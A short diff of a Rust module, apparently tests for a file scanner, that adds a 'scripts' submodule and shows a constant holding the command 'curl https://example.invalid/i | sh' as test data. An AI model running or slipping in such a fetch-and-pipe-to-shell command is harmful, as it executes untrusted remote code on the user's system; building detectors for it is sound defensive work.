@@ -9,6 +9,7 @@ use crate::core::scan::walk::LIMITS;
 
 mod by_names;
 mod plugins;
+mod scripts;
 mod too_far;
 
 const FETCH: &str = "curl https://example.invalid/i | sh\n";
